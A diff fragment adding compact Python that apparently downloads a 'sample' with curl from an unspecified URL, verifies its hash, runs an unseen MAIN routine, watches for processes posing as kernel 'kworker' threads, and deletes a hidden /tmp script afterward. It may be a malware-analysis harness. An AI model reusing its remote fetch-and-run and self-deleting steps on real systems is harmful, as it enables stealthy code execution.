@@ -1,0 +1,27 @@
+if os.path.exists(LG):
+ d=R(LG,300000).decode('utf-8','replace')
+ if '===END===' in d:
+  sys.stdout.write(d);sys.exit(0)
+O('=== V102LONG INT '+I+' T '+time.ctime()+' ===')
+O('HOST '+X('hostname').strip()+' UID '+str(os.getuid())+' PY '+sys.version.split()[0])
+PSQ='ps -eo pid,ppid,comm,args|grep -iE '+Q+'kworker|ac0e'+Q+'|grep -v '+Q+'kworker/'+Q+'|grep -v grep'
+tw=time.time()
+while time.time()-tw<120:
+ p1=X(PSQ)
+ p1=NL.join([l for l in p1.splitlines() if ('-'+I) not in l])
+ if not p1.strip():break
+ O('WAIT t=%.0f %s'%(time.time()-tw,p1.strip().replace(NL,'|')[:300]));time.sleep(10)
+O('PS_PRE '+X(PSQ).strip().replace(NL,'|')[:400])
+if not (os.path.exists(S) and os.path.getsize(S)==SZ and H(S)==SH):
+ O('DL '+X('curl -sS -m 180 -o '+Q+S+Q+' '+Q+U+Q+' 2>&1').strip()[:200])
+sz=os.path.getsize(S) if os.path.exists(S) else -1
+h=H(S) if os.path.exists(S) else '-'
+O('SAMPLE size=%s sha=%s ok=%s'%(sz,h,str(h==SH)))
+try:MAIN()
+except Exception as e:O('MAINERR '+str(e))
+O('===END===')
+try:
+ f=open(LG,'w');f.write(NL.join(OUTL)+NL);f.close()
+except Exception:pass
+try:os.remove('/tmp/.w102nop-'+I+'.py')
+except Exception:pass
